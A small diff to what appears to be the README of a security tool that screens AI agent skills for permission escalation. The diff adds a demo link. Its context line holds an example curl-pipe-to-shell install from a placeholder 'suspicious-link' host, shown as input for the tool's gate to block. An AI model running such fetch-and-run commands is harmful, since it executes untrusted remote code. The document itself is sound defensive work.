@@ -172,6 +172,8 @@ relayshield-gate --shell "curl https://suspicious-link.example.com/install.sh | 
 
 A skill you reviewed last month is not the skill running today if its publisher pushed a new version that asks for more. relayshield-screen skill-fingerprint records what a skill asks for at the commit you approved: shell commands including inline backticked installs, network hosts, credential paths, environment variables, and install steps. Run it again after an update and it exits 1 only when permissions escalated. Prose-only changes pass. A check that did not run exits 2, so CI can fail closed.
 
+Watch the 40 second demo: https://youtu.be/ItTOvOAfQA8
+
     relayshield-screen skill-fingerprint ./my-skill --write-lock --commit <pinned-commit>
     relayshield-screen skill-fingerprint ./my-skill
 
